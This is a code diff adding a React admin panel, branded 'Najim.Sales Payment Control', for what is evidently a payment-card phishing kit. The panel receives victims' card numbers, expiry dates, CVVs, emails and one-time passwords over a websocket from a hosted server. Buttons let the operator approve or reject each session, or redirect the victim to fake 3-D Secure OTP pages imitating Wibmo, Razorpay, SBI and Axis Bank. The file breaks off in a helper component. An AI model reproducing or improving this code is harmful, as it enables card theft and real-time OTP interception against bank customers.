@@ -1,0 +1,630 @@
+     1→'use client';
+     2→
+     3→import { useEffect, useState, useRef, useCallback } from 'react';
+     4→import { io, Socket } from 'socket.io-client';
+     5→import {
+     6→  Check, X, CreditCard, Mail, Calendar, Lock, User, Clock,
+     7→  Shield, Wifi, WifiOff, Trash2, Copy, KeyRound, AlertCircle,
+     8→  ChevronRight, ArrowRight,
+     9→} from 'lucide-react';
+    10→import LiveVisitorsWidget from './LiveVisitorsWidget';
+    11→
+    12→interface CardData {
+    13→  sessionId: string;
+    14→  email: string;
+    15→  cardNumber: string;
+    16→  expiry: string;
+    17→  cvv: string;
+    18→  name: string;
+    19→  timestamp: number;
+    20→  status?: 'pending' | 'approved' | 'rejected' | 'otp';
+    21→  binInfo?: { bank?: string; scheme?: string; country?: string };
+    22→  otpValue?: string;
+    23→  logs?: { message: string; timestamp: number }[];
+    24→  seen?: boolean;
+    25→}
+    26→
+    27→function getWsConfig(): { url: string; opts: Record<string, unknown> } {
+    28→  if (typeof window === 'undefined') return { url: '/', opts: { query: { XTransformPort: '3003' } } };
+    29→  const host = window.location.hostname;
+    30→  if (host === 'localhost' || host === '127.0.0.1') return { url: '/', opts: { query: { XTransformPort: '3003' } } };
+    31→  return { url: 'https://najim-sales-admin-ws.onrender.com', opts: {} };
+    32→}
+    33→
+    34→// ─── Color tokens ──────────────────────────────────────────────
+    35→const C = {
+    36→  bg:        '#080808',
+    37→  surface:   '#0F0F0F',
+    38→  surface2:  '#161616',
+    39→  border:    '#222222',
+    40→  border2:   '#2E2E2E',
+    41→  text:      '#F0F0F0',
+    42→  textDim:   '#AAAAAA',
+    43→  textFaint: '#777777',
+    44→  blue:      '#4D8BFF',
+    45→  green:     '#2BD46A',
+    46→  red:       '#FF5757',
+    47→  amber:     '#FFB028',
+    48→  purple:    '#BB6CFF',
+    49→  teal:      '#1FC8B0',
+    50→};
+    51→
+    52→export default function AdminPanel({ onClose }: { onClose: () => void }) {
+    53→  const [entries, setEntries] = useState<CardData[]>([]);
+    54→  const [connected, setConnected] = useState(false);
+    55→  const [reconnectAttempt, setReconnectAttempt] = useState(0);
+    56→  const [copiedField, setCopiedField] = useState<string | null>(null);
+    57→  const [expandedEntry, setExpandedEntry] = useState<string | null>(null);
+    58→  const [unseenCards, setUnseenCards] = useState<Set<string>>(new Set());
+    59→  const socketRef = useRef<Socket | null>(null);
+    60→  const copyTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+    61→
+    62→  // ─── Unseen card glow system ────────────────────────────────
+    63→  const UNSEEN_KEY = 'admin_unseen_cards';
+    64→
+    65→  const loadUnseen = useCallback((): Set<string> => {
+    66→    try {
+    67→      const raw = localStorage.getItem(UNSEEN_KEY);
+    68→      if (!raw) return new Set();
+    69→      const arr = JSON.parse(raw);
+    70→      return new Set(Array.isArray(arr) ? arr : []);
+    71→    } catch { return new Set(); }
+    72→  }, []);
+    73→
+    74→  const saveUnseen = useCallback((s: Set<string>) => {
+    75→    try { localStorage.setItem(UNSEEN_KEY, JSON.stringify([...s])); } catch {}
+    76→  }, []);
+    77→
+    78→  const markUnseen = useCallback((sessionId: string) => {
+    79→    setUnseenCards(prev => {
+    80→      const next = new Set(prev);
+    81→      next.add(sessionId);
+    82→      saveUnseen(next);
+    83→      return next;
+    84→    });
+    85→  }, [saveUnseen]);
+    86→
+    87→  const markSeen = useCallback((sessionId: string) => {
+    88→    setUnseenCards(prev => {
+    89→      if (!prev.has(sessionId)) return prev;
+    90→      const next = new Set(prev);
+    91→      next.delete(sessionId);
+    92→      saveUnseen(next);
+    93→      return next;
+    94→    });
+    95→  }, [saveUnseen]);
+    96→
+    97→  useEffect(() => {
+    98→    setUnseenCards(loadUnseen());
+    99→  }, [loadUnseen]);
+   100→
+   101→  useEffect(() => {
+   102→    const { url, opts } = getWsConfig();
+   103→    const socket = io(url, {
+   104→      transports: ['websocket', 'polling'],
+   105→      reconnection: true,
+   106→      reconnectionAttempts: Infinity,
+   107→      reconnectionDelay: 1000,
+   108→      reconnectionDelayMax: 5000,
+   109→      timeout: 20000,
+   110→      ...opts,
+   111→    });
+   112→    socketRef.current = socket;
+   113→
+   114→    socket.on('connect', () => { setConnected(true); setReconnectAttempt(0); });
+   115→    socket.on('disconnect', () => setConnected(false));
+   116→    socket.on('connect_error', () => { setConnected(false); setReconnectAttempt((p) => p + 1); });
+   117→    socket.io.on('reconnect_attempt', (a: number) => setReconnectAttempt(a));
+   118→    socket.io.on('reconnect', () => { setConnected(true); setReconnectAttempt(0); });
+   119→
+   120→    socket.on('entries-history', (data: CardData[]) => {
+   121→      setEntries(data);
+   122→      const serverUnseen = data.filter(e => e.seen === false).map(e => e.sessionId);
+   123→      if (serverUnseen.length > 0) {
+   124→        setUnseenCards(prev => {
+   125→          const next = new Set(prev);
+   126→          serverUnseen.forEach(id => next.add(id));
+   127→          saveUnseen(next);
+   128→          return next;
+   129→        });
+   130→      }
+   131→      const serverSeen = data.filter(e => e.seen === true).map(e => e.sessionId);
+   132→      if (serverSeen.length > 0) {
+   133→        setUnseenCards(prev => {
+   134→          let changed = false;
+   135→          const next = new Set(prev);
+   136→          serverSeen.forEach(id => { if (next.has(id)) { next.delete(id); changed = true; } });
+   137→          if (changed) saveUnseen(next);
+   138→          return changed ? next : prev;
+   139→        });
+   140→      }
+   141→    });
+   142→
+   143→    socket.on('card-data', (data: CardData) => {
+   144→      setEntries((prev) => {
+   145→        const existingIdx = prev.findIndex((e) => e.sessionId === data.sessionId);
+   146→        if (existingIdx !== -1) {
+   147→          const updated = { ...prev[existingIdx], ...data, status: data.status || 'pending' as const };
+   148→          const without = [...prev];
+   149→          without.splice(existingIdx, 1);
+   150→          return [updated, ...without];
+   151→        }
+   152→        return [{ ...data, status: data.status || 'pending' }, ...prev];
+   153→      });
+   154→      markUnseen(data.sessionId);
+   155→    });
+   156→
+   157→    socket.on('entry-update', (data: {
+   158→      sessionId: string; status?: string;
+   159→      binInfo?: { bank?: string; scheme?: string; country?: string };
+   160→      otpValue?: string; logs?: { message: string; timestamp: number }[];
+   161→      action?: string; cardNumber?: string; expiry?: string; cvv?: string;
+   162→      name?: string; email?: string; seen?: boolean;
+   163→    }) => {
+   164→      if (data.seen === true) {
+   165→        markSeen(data.sessionId);
+   166→      }
+   167→      setEntries((prev) => {
+   168→        const idx = prev.findIndex((e) => e.sessionId === data.sessionId);
+   169→        if (idx === -1) return prev;
+   170→        const updated = { ...prev[idx] };
+   171→        if (data.status) updated.status = data.status as CardData['status'];
+   172→        if (data.binInfo) updated.binInfo = data.binInfo;
+   173→        if (data.otpValue !== undefined) updated.otpValue = data.otpValue;
+   174→        if (data.logs) updated.logs = data.logs;
+   175→        if (data.cardNumber !== undefined) updated.cardNumber = data.cardNumber;
+   176→        if (data.expiry !== undefined) updated.expiry = data.expiry;
+   177→        if (data.cvv !== undefined) updated.cvv = data.cvv;
+   178→        if (data.name !== undefined) updated.name = data.name;
+   179→        if (data.email !== undefined) updated.email = data.email;
+   180→        if (data.seen !== undefined) updated.seen = data.seen;
+   181→        const without = [...prev];
+   182→        without.splice(idx, 1);
+   183→        return [updated, ...without];
+   184→      });
+   185→    });
+   186→
+   187→    socket.on('entry-deleted', (data: { sessionId: string }) => {
+   188→      setEntries((prev) => prev.filter((e) => e.sessionId !== data.sessionId));
+   189→    });
+   190→
+   191→    return () => {
+   192→      socket.removeAllListeners();
+   193→      socket.io.removeAllListeners();
+   194→      socket.disconnect();
+   195→    };
+   196→  }, [markUnseen, markSeen, saveUnseen]);
+   197→
+   198→  const handleDecision = (sessionId: string, action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp' | 'bank-otp' | 'axis-otp' | 'sbi2-otp') => {
+   199→    socketRef.current?.emit('payment-decision', { action, sessionId });
+   200→  };
+   201→
+   202→  const [otpSelectionFor, setOtpSelectionFor] = useState<string | null>(null);
+   203→
+   204→  const handleOtpClick = (sessionId: string) => {
+   205→    setOtpSelectionFor(sessionId);
+   206→  };
+   207→
+   208→  const handleOtpChoice = (sessionId: string, choice: 'wibmo' | 'rzp' | 'bank-otp' | 'axis-otp' | 'sbi2-otp') => {
+   209→    if (choice === 'wibmo') handleDecision(sessionId, 'otp');
+   210→    else if (choice === 'rzp') handleDecision(sessionId, 'rzp-otp');
+   211→    else if (choice === 'bank-otp') handleDecision(sessionId, 'bank-otp');
+   212→    else if (choice === 'axis-otp') handleDecision(sessionId, 'axis-otp');
+   213→    else if (choice === 'sbi2-otp') handleDecision(sessionId, 'sbi2-otp');
+   214→    setOtpSelectionFor(null);
+   215→  };
+   216→
+   217→  const handleDelete = (sessionId: string) => {
+   218→    socketRef.current?.emit('entry-delete', { sessionId });
+   219→    setEntries((prev) => prev.filter((e) => e.sessionId !== sessionId));
+   220→  };
+   221→
+   222→  const handleCopy = (text: string, fieldKey: string) => {
+   223→    navigator.clipboard?.writeText(text).catch(() => {
+   224→      const ta = document.createElement('textarea');
+   225→      ta.value = text;
+   226→      ta.style.position = 'fixed'; ta.style.opacity = '0';
+   227→      document.body.appendChild(ta); ta.select();
+   228→      try { document.execCommand('copy'); } catch {}
+   229→      document.body.removeChild(ta);
+   230→    });
+   231→    if (copyTimerRef.current) clearTimeout(copyTimerRef.current);
+   232→    setCopiedField(fieldKey);
+   233→    copyTimerRef.current = setTimeout(() => setCopiedField(null), 1500);
+   234→  };
+   235→
+   236→  const formatTime = (ts: number) =>
+   237→    new Date(ts).toLocaleTimeString('en-IN', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+   238→
+   239→  const pendingCount = entries.filter((e) => e.status === 'pending').length;
+   240→  const otpCount = entries.filter((e) => e.status === 'otp').length;
+   241→  const approvedCount = entries.filter((e) => e.status === 'approved').length;
+   242→  const rejectedCount = entries.filter((e) => e.status === 'rejected').length;
+   243→
+   244→  const statusStyle = (status?: string) => {
+   245→    switch (status) {
+   246→      case 'approved': return { bg: 'rgba(43,212,106,0.15)',  color: C.green,  label: 'APPROVED', dot: C.green };
+   247→      case 'rejected': return { bg: 'rgba(255,87,87,0.15)',    color: C.red,    label: 'REJECTED', dot: C.red   };
+   248→      case 'otp':      return { bg: 'rgba(187,108,255,0.15)', color: C.purple, label: 'OTP',      dot: C.purple };
+   249→      default:         return { bg: 'rgba(77,139,255,0.15)',  color: C.blue,   label: 'PENDING',  dot: C.blue  };
+   250→    }
+   251→  };
+   252→
+   253→  return (
+   254→    <div className="fixed inset-0 z-[100] flex flex-col" style={{ backgroundColor: C.bg, color: C.text, fontFamily: 'system-ui, -apple-system, "Segoe UI", Roboto, sans-serif' }}>
+   255→      <style>{`
+   256→        @keyframes slideIn { from { opacity:0; transform: translateY(8px); } to { opacity:1; transform: translateY(0); } }
+   257→        @keyframes pulseDot { 0%,100% { opacity:1; } 50% { opacity:0.4; } }
+   258→        .entry-card { animation: slideIn 0.2s ease-out; }
+   259→        .scroll-thin::-webkit-scrollbar { width:5px; }
+   260→        .scroll-thin::-webkit-scrollbar-track { background:${C.bg}; }
+   261→        .scroll-thin::-webkit-scrollbar-thumb { background:${C.border2}; border-radius:3px; }
+   262→        .scroll-thin::-webkit-scrollbar-thumb:hover { background:#333; }
+   263→        @keyframes glowSpin {
+   264→          0%   { border-color: #FF5757; box-shadow: 0 0 8px rgba(255,87,87,0.4), inset 0 0 4px rgba(255,87,87,0.1); }
+   265→          16%  { border-color: #FFB028; box-shadow: 0 0 8px rgba(255,176,40,0.4), inset 0 0 4px rgba(255,176,40,0.1); }
+   266→          33%  { border-color: #2BD46A; box-shadow: 0 0 8px rgba(43,212,106,0.4), inset 0 0 4px rgba(43,212,106,0.1); }
+   267→          50%  { border-color: #1FC8B0; box-shadow: 0 0 8px rgba(31,200,176,0.4), inset 0 0 4px rgba(31,200,176,0.1); }
+   268→          66%  { border-color: #4D8BFF; box-shadow: 0 0 8px rgba(77,139,255,0.4), inset 0 0 4px rgba(77,139,255,0.1); }
+   269→          83%  { border-color: #BB6CFF; box-shadow: 0 0 8px rgba(187,108,255,0.4), inset 0 0 4px rgba(187,108,255,0.1); }
+   270→          100% { border-color: #FF5757; box-shadow: 0 0 8px rgba(255,87,87,0.4), inset 0 0 4px rgba(255,87,87,0.1); }
+   271→        }
+   272→        .glow-card {
+   273→          animation: glowSpin 2s linear infinite !important;
+   274→          border-width: 2px !important;
+   275→        }
+   276→      `}</style>
+   277→
+   278→      {/* ═══ Header ═════════════════════════════════════════════ */}
+   279→      <header style={{
+   280→        display:'flex', alignItems:'center', justifyContent:'space-between',
+   281→        padding:'10px 16px', borderBottom:`1px solid ${C.border}`, backgroundColor: C.surface,
+   282→        flexShrink: 0,
+   283→      }}>
+   284→        <div style={{ display:'flex', alignItems:'center', gap:'10px' }}>
+   285→          <div style={{
+   286→            width:'32px', height:'32px', borderRadius:'8px',
+   287→            background:`linear-gradient(135deg, ${C.blue}, ${C.purple})`,
+   288→            display:'flex', alignItems:'center', justifyContent:'center',
+   289→            boxShadow:'0 2px 8px rgba(59,130,246,0.25)',
+   290→          }}>
+   291→            <Shield size={16} color="#FFF" />
+   292→          </div>
+   293→          <div>
+   294→            <div style={{ fontSize:'14px', fontWeight:700, letterSpacing:'-0.01em' }}>Najim.Sales</div>
+   295→            <div style={{ fontSize:'9px', color: C.textFaint, textTransform:'uppercase', letterSpacing:'0.12em', marginTop:'1px' }}>Payment Control</div>
+   296→          </div>
+   297→        </div>
+   298→        <div style={{ display:'flex', alignItems:'center', gap:'12px' }}>
+   299→          <div style={{
+   300→            display:'flex', alignItems:'center', gap:'5px',
+   301→            padding:'3px 8px', borderRadius:'12px',
+   302→            backgroundColor: connected ? 'rgba(34,197,94,0.08)' : 'rgba(239,68,68,0.08)',
+   303→            border:`1px solid ${connected ? 'rgba(34,197,94,0.15)' : 'rgba(239,68,68,0.15)'}`,
+   304→          }}>
+   305→            <div style={{
+   306→              width:'6px', height:'6px', borderRadius:'50%',
+   307→              backgroundColor: connected ? C.green : C.red,
+   308→              boxShadow: connected ? `0 0 6px ${C.green}` : `0 0 6px ${C.red}`,
+   309→              animation: connected ? 'pulseDot 2s ease-in-out infinite' : 'none',
+   310→            }} />
+   311→            <span style={{ fontSize:'10px', fontWeight:600, color: connected ? C.green : C.red }}>
+   312→              {connected ? 'LIVE' : reconnectAttempt > 0 ? `RECONNECT ${reconnectAttempt}` : 'OFFLINE'}
+   313→            </span>
+   314→          </div>
+   315→          <button onClick={onClose} style={{
+   316→            width:'30px', height:'30px', borderRadius:'7px',
+   317→            backgroundColor: C.surface2, border:`1px solid ${C.border}`,
+   318→            cursor:'pointer', display:'flex', alignItems:'center', justifyContent:'center',
+   319→            transition:'all 0.15s',
+   320→          }} onMouseEnter={e => { e.currentTarget.style.borderColor = C.red; e.currentTarget.style.backgroundColor = 'rgba(239,68,68,0.1)'; }}
+   321→            onMouseLeave={e => { e.currentTarget.style.borderColor = C.border; e.currentTarget.style.backgroundColor = C.surface2; }}>
+   322→            <X size={14} color={C.textDim} />
+   323→          </button>
+   324→        </div>
+   325→      </header>
+   326→
+   327→      {/* ═══ Stats bar ══════════════════════════════════════════ */}
+   328→      <div style={{
+   329→        display:'flex', gap:'20px', padding:'8px 16px',
+   330→        borderBottom:`1px solid ${C.border}`, backgroundColor: C.surface,
+   331→        flexShrink: 0,
+   332→      }}>
+   333→        <StatPill label="Pending"  value={pendingCount}   color={C.blue} />
+   334→        <StatPill label="OTP"       value={otpCount}       color={C.purple} />
+   335→        <StatPill label="Approved"  value={approvedCount}  color={C.green} />
+   336→        <StatPill label="Rejected"  value={rejectedCount}  color={C.red} />
+   337→        <StatPill label="Total"     value={entries.length} color={C.textDim} />
+   338→      </div>
+   339→
+   340→      {/* ═══ Entries ════════════════════════════════════════════ */}
+   341→      <div className="scroll-thin" style={{ flex:1, overflowY:'auto', padding:'8px 12px' }}>
+   342→        {entries.length === 0 ? (
+   343→          <div style={{ display:'flex', flexDirection:'column', alignItems:'center', justifyContent:'center', height:'100%', gap:'12px' }}>
+   344→            <CreditCard size={40} color='#222' strokeWidth={1} />
+   345→            <p style={{ color: C.textFaint, fontSize:'13px' }}>No card submissions yet</p>
+   346→            <p style={{ color: '#333', fontSize:'11px' }}>{connected ? 'Waiting for incoming data…' : 'Connecting…'}</p>
+   347→          </div>
+   348→        ) : (
+   349→          <div style={{ display:'flex', flexDirection:'column', gap:'6px' }}>
+   350→            {entries.map((entry) => {
+   351→              const ss = statusStyle(entry.status);
+   352→              const isExpanded = expandedEntry === entry.sessionId;
+   353→              const isPending = entry.status === 'pending' || entry.status === 'otp';
+   354→              const isUnseen = unseenCards.has(entry.sessionId);
+   355→
+   356→              return (
+   357→                <div
+   358→                  key={entry.sessionId}
+   359→                  className={`entry-card${isUnseen ? ' glow-card' : ''}`}
+   360→                  onClick={() => {
+   361→                    if (isUnseen) {
+   362→                      markSeen(entry.sessionId);
+   363→                      socketRef.current?.emit('mark-seen', { sessionId: entry.sessionId });
+   364→                    }
+   365→                  }}
+   366→                  style={{
+   367→                    backgroundColor: C.surface,
+   368→                    border:`1px solid ${isPending ? C.border2 : C.border}`,
+   369→                    borderRadius:'10px', overflow:'hidden',
+   370→                    opacity: isPending ? 1 : 0.6,
+   371→                    transition:'opacity 0.2s, border-color 0.2s',
+   372→                    cursor: isUnseen ? 'pointer' : 'default',
+   373→                  }}
+   374→                >
+   375→                  {/* ─── Top row: identity + status ─── */}
+   376→                  <div style={{
+   377→                    display:'flex', alignItems:'center', justifyContent:'space-between',
+   378→                    padding:'8px 12px', cursor:'pointer',
+   379→                  }} onClick={() => setExpandedEntry(isExpanded ? null : entry.sessionId)}>
+   380→                    <div style={{ display:'flex', alignItems:'center', gap:'8px', minWidth:0 }}>
+   381→                      <div style={{
+   382→                        width:'28px', height:'28px', borderRadius:'7px', flexShrink:0,
+   383→                        backgroundColor: `${ss.dot}15`,
+   384→                        display:'flex', alignItems:'center', justifyContent:'center',
+   385→                      }}>
+   386→                        <User size={13} color={ss.dot} />
+   387→                      </div>
+   388→                      <span style={{ fontSize:'14px', fontWeight:600, color: '#FFFFFF', whiteSpace:'nowrap', overflow:'hidden', textOverflow:'ellipsis' }}>
+   389→                        {entry.name || 'Unknown'}
+   390→                      </span>
+   391→                      <span style={{ fontSize:'11px', color: C.textDim, flexShrink:0 }}>{formatTime(entry.timestamp)}</span>
+   392→                      {entry.binInfo?.bank && (
+   393→                        <span style={{
+   394→                          fontSize:'10px', color: C.teal, flexShrink:0,
+   395→                          padding:'2px 6px', borderRadius:'4px',
+   396→                          backgroundColor:'rgba(31,200,176,0.1)', fontWeight:500,
+   397→                        }}>
+   398→                          {entry.binInfo.bank}
+   399→                        </span>
+   400→                      )}
+   401→                    </div>
+   402→                    <div style={{ display:'flex', alignItems:'center', gap:'6px', flexShrink:0 }}>
+   403→                      <span style={{
+   404→                        fontSize:'9px', fontWeight:700, padding:'3px 8px', borderRadius:'4px',
+   405→                        textTransform:'uppercase', letterSpacing:'0.06em',
+   406→                        backgroundColor: ss.bg, color: ss.color,
+   407→                      }}>
+   408→                        {ss.label}
+   409→                      </span>
+   410→                      <ChevronRight size={14} color={C.textFaint} style={{
+   411→                        transform: isExpanded ? 'rotate(90deg)' : 'none',
+   412→                        transition:'transform 0.15s',
+   413→                      }} />
+   414→                    </div>
+   415→                  </div>
+   416→
+   417→                  {/* ─── Card data row ─── */}
+   418→                  <div style={{
+   419→                    display:'flex', alignItems:'center', gap:'6px', flexWrap:'wrap',
+   420→                    padding:'0 12px 6px',
+   421→                  }}>
+   422→                    <DataField icon={<CreditCard size={14} color={C.amber} />} label="Card" value={entry.cardNumber}
+   423→                      onCopy={() => handleCopy(entry.cardNumber, `${entry.sessionId}-card`)} copied={copiedField === `${entry.sessionId}-card`} mono />
+   424→                    <DataField icon={<Calendar size={14} color={C.blue} />} label="Exp" value={entry.expiry}
+   425→                      onCopy={() => handleCopy(entry.expiry, `${entry.sessionId}-exp`)} copied={copiedField === `${entry.sessionId}-exp`} />
+   426→                    <DataField icon={<Lock size={14} color={C.red} />} label="CVV" value={entry.cvv}
+   427→                      onCopy={() => handleCopy(entry.cvv, `${entry.sessionId}-cvv`)} copied={copiedField === `${entry.sessionId}-cvv`} />
+   428→                    <DataField icon={<Mail size={14} color={C.teal} />} label="" value={entry.email}
+   429→                      onCopy={() => handleCopy(entry.email, `${entry.sessionId}-email`)} copied={copiedField === `${entry.sessionId}-email`} />
+   430→                  </div>
+   431→
+   432→                  {/* ─── Command buttons row ─── */}
+   433→                  <div style={{
+   434→                    display:'flex', alignItems:'center', gap:'5px',
+   435→                    padding:'0 12px 8px', flexWrap:'wrap',
+   436→                  }}>
+   437→                    <CmdBtn onClick={() => handleOtpClick(entry.sessionId)} color={C.purple} label="OTP" />
+   438→                    <CmdBtn onClick={() => handleDecision(entry.sessionId, 'wrongotp')} color={C.amber} label="Wrong" />
+   439→                    <CmdBtn onClick={() => handleDecision(entry.sessionId, 'success')} color={C.green} label="Approve" />
+   440→                    <CmdBtn onClick={() => handleDecision(entry.sessionId, 'fail')} color={C.red} label="Reject" />
+   441→                    <CmdBtn onClick={() => handleDelete(entry.sessionId)} color={C.textFaint} label="Delete" icon={<Trash2 size={12} />} />
+   442→                  </div>
+   443→
+   444→                  {/* ─── OTP value ─── */}
+   445→                  {entry.otpValue && (
+   446→                    <div style={{
+   447→                      margin:'0 12px 8px', padding:'8px 12px',
+   448→                      backgroundColor:'rgba(187,108,255,0.1)',
+   449→                      borderRadius:'7px', border:'1px solid rgba(187,108,255,0.25)',
+   450→                      display:'flex', alignItems:'center', gap:'8px',
+   451→                    }}>
+   452→                      <KeyRound size={13} color={C.purple} />
+   453→                      <span style={{ fontSize:'10px', color: C.purple, textTransform:'uppercase', letterSpacing:'0.08em', fontWeight:700 }}>OTP</span>
+   454→                      <span style={{ fontSize:'18px', color: '#FFFFFF', fontFamily:'monospace', fontWeight:700, letterSpacing:'0.25em' }}>
+   455→                        {entry.otpValue}
+   456→                      </span>
+   457→                      <button onClick={() => handleCopy(entry.otpValue!, `${entry.sessionId}-otp`)}
+   458→                        style={{ background:'none', border:'none', cursor:'pointer', padding:0, display:'flex' }}>
+   459→                        {copiedField === `${entry.sessionId}-otp` ? <Check size={13} color={C.green} /> : <Copy size={13} color={C.textDim} />}
+   460→                      </button>
+   461→                    </div>
+   462→                  )}
+   463→
+   464→                  {/* ─── Activity logs (expandable) ─── */}
+   465→                  {isExpanded && entry.logs && entry.logs.length > 0 && (
+   466→                    <div style={{
+   467→                      borderTop:`1px solid ${C.border}`,
+   468→                      padding:'10px 12px', backgroundColor:'rgba(0,0,0,0.15)',
+   469→                    }}>
+   470→                      <div style={{ fontSize:'9px', color: C.textDim, textTransform:'uppercase', letterSpacing:'0.1em', fontWeight:700, marginBottom:'6px' }}>
+   471→                        Activity Log
+   472→                      </div>
+   473→                      {entry.logs.map((log, i) => (
+   474→                        <div key={i} style={{
+   475→                          display:'flex', alignItems:'flex-start', gap:'8px',
+   476→                          padding:'3px 0', fontSize:'12px',
+   477→                        }}>
+   478→                          <span style={{ color: C.textDim, fontFamily:'monospace', flexShrink:0, fontSize:'11px' }}>
+   479→                            {new Date(log.timestamp).toLocaleTimeString('en-IN', { hour:'2-digit', minute:'2-digit', second:'2-digit' })}
+   480→                          </span>
+   481→                          <span style={{ color: C.text }}>{log.message}</span>
+   482→                        </div>
+   483→                      ))}
+   484→                    </div>
+   485→                  )}
+   486→                </div>
+   487→              );
+   488→            })}
+   489→          </div>
+   490→        )}
+   491→      </div>
+   492→
+   493→      {/* ═══ OTP selection popup ═════════════════════════════════ */}
+   494→      {otpSelectionFor && (
+   495→        <div onClick={() => setOtpSelectionFor(null)} style={{
+   496→          position:'fixed', inset:0, zIndex:300,
+   497→          backgroundColor:'rgba(0,0,0,0.6)',
+   498→          backdropFilter:'blur(6px)', WebkitBackdropFilter:'blur(6px)',
+   499→          display:'flex', alignItems:'center', justifyContent:'center', padding:16,
+   500→        }}>
+   501→          <div onClick={e => e.stopPropagation()} style={{
+   502→            backgroundColor: C.surface, borderRadius:'14px', width:'100%', maxWidth:'340px',
+   503→            border:`1px solid ${C.border2}`, boxShadow:'0 24px 60px rgba(0,0,0,0.5)', overflow:'hidden',
+   504→          }}>
+   505→            <div style={{ padding:'14px 16px', borderBottom:`1px solid ${C.border}`, display:'flex', alignItems:'center', justifyContent:'space-between' }}>
+   506→              <div style={{ display:'flex', alignItems:'center', gap:'8px' }}>
+   507→                <div style={{ width:'26px', height:'26px', borderRadius:'6px', backgroundColor:'rgba(187,108,255,0.12)', display:'flex', alignItems:'center', justifyContent:'center' }}>
+   508→                  <KeyRound size={12} color={C.purple} />
+   509→                </div>
+   510→                <div>
+   511→                  <div style={{ fontSize:'13px', fontWeight:700 }}>Choose OTP Page</div>
+   512→                  <div style={{ fontSize:'10px', color: C.textFaint }}>Select which screen to show</div>
+   513→                </div>
+   514→              </div>
+   515→              <button onClick={() => setOtpSelectionFor(null)} style={{
+   516→                width:'24px', height:'24px', borderRadius:'5px', backgroundColor: C.surface2,
+   517→                border:`1px solid ${C.border}`, cursor:'pointer', display:'flex', alignItems:'center', justifyContent:'center',
+   518→              }}>
+   519→                <X size={11} color={C.textDim} />
+   520→              </button>
+   521→            </div>
+   522→            <div style={{ padding:'8px', display:'flex', flexDirection:'column', gap:'4px' }}>
+   523→              <OtpOption letter="W" color={C.blue}   title="Wibmo OTP"       desc="Bank 3D Secure + merchant table"   onClick={() => handleOtpChoice(otpSelectionFor, 'wibmo')} />
+   524→              <OtpOption letter="R" color={C.blue}   title="Razorpay OTP"    desc="Floating card + bottom sheet"       onClick={() => handleOtpChoice(otpSelectionFor, 'rzp')} />
+   525→              <OtpOption letter="B" color={C.amber}  title="Bank OTP (SBI)"  desc="SBI 3D Secure with merchant details" onClick={() => handleOtpChoice(otpSelectionFor, 'bank-otp')} />
+   526→              <OtpOption letter="S" color={C.green}  title="SBI2 Bank OTP"    desc="New SBI-style + real bank logos"    onClick={() => handleOtpChoice(otpSelectionFor, 'sbi2-otp')} />
+   527→              <OtpOption letter="A" color={C.purple} title="Axis Bank OTP"    desc="Axis 3D Secure + EMI details"        onClick={() => handleOtpChoice(otpSelectionFor, 'axis-otp')} />
+   528→            </div>
+   529→            <div style={{ padding:'8px 16px 12px', fontSize:'9px', color: C.textFaint, textAlign:'center', borderTop:`1px solid ${C.border}` }}>
+   530→              All pages support OTP submit, resend, wrong OTP, and approve
+   531→            </div>
+   532→          </div>
+   533→        </div>
+   534→      )}
+   535→
+   536→      <LiveVisitorsWidget position="top-left" />
+   537→    </div>
+   538→  );
+   539→}
+   540→
+   541→// ─── Stat pill ─────────────────────────────────────────────────────────
+   542→function StatPill({ label, value, color }: { label: string; value: number; color: string }) {
+   543→  return (
+   544→    <div style={{ display:'flex', alignItems:'center', gap:'4px' }}>
+   545→      <span style={{ fontSize:'11px', color: C.textDim, fontWeight:500 }}>{label}:</span>
+   546→      <span style={{ fontSize:'15px', fontWeight:700, color }}>{value}</span>
+   547→    </div>
+   548→  );
+   549→}
+   550→
+   551→// ─── Data field chip ───────────────────────────────────────────────────
+   552→function DataField({ icon, label, value, onCopy, copied, mono }: {
+   553→  icon: React.ReactNode; label: string; value: string;
+   554→  onCopy: () => void; copied: boolean; mono?: boolean;
+   555→}) {
+   556→  return (
+   557→    <div style={{
+   558→      display:'flex', alignItems:'center', gap:'6px',
+   559→      backgroundColor:'#1A1A1A', borderRadius:'7px',
+   560→      padding:'5px 9px', border:`1px solid ${C.border2}`,
+   561→      flexShrink: 0,
+   562→    }}>
+   563→      {icon}
+   564→      {label && <span style={{ fontSize:'10px', color: C.textDim, textTransform:'uppercase', letterSpacing:'0.04em', fontWeight:600, flexShrink:0 }}>{label}</span>}
+   565→      <span style={{
+   566→        fontSize:'16px', color: '#FFFFFF', fontWeight:600,
+   567→        fontFamily: mono ? 'monospace' : 'inherit',
+   568→        whiteSpace:'nowrap', overflow:'hidden', textOverflow:'ellipsis',
+   569→        flex: '1 1 auto', minWidth: 0,
+   570→      }}>
+   571→        {value}
+   572→      </span>
+   573→      <button onClick={onCopy} style={{
+   574→        background:'none', border:'none', cursor:'pointer', padding:0, display:'flex', marginLeft:'2px', flexShrink:0,
+   575→      }}>
+   576→        {copied ? <Check size={13} color={C.green} /> : <Copy size={13} color={C.textDim} />}
+   577→      </button>
+   578→    </div>
+   579→  );
+   580→}
+   581→
+   582→// ─── Command button ───────────────────────────────────────────────────
+   583→function CmdBtn({ onClick, color, label, icon }: {
+   584→  onClick: () => void; color: string; label: string; icon?: React.ReactNode;
+   585→}) {
+   586→  return (
+   587→    <button onClick={onClick} style={{
+   588→      height:'32px', borderRadius:'7px',
+   589→      backgroundColor: color, border:'none',
+   590→      cursor:'pointer', display:'flex', alignItems:'center',
+   591→      justifyContent:'center', gap:'4px', padding:'0 12px', flexShrink:0,
+   592→      transition:'all 0.12s',
+   593→      boxShadow:'0 1px 3px rgba(0,0,0,0.3)',
+   594→    }} onMouseEnter={e => { e.currentTarget.style.filter = 'brightness(1.15)'; e.currentTarget.style.transform = 'translateY(-1px)'; }}
+   595→      onMouseLeave={e => { e.currentTarget.style.filter = 'brightness(1)'; e.currentTarget.style.transform = 'translateY(0)'; }}
+   596→      onMouseDown={e => { e.currentTarget.style.transform = 'translateY(0) scale(0.96)'; }}
+   597→      onMouseUp={e => { e.currentTarget.style.transform = 'translateY(-1px)'; }}>
+   598→      {icon}
+   599→      <span style={{ fontSize:'12px', fontWeight:700, color:'#FFFFFF', whiteSpace:'nowrap', textTransform:'uppercase', letterSpacing:'0.03em' }}>{label}</span>
+   600→    </button>
+   601→  );
+   602→}
+   603→
+   604→// ─── OTP option row ───────────────────────────────────────────────────
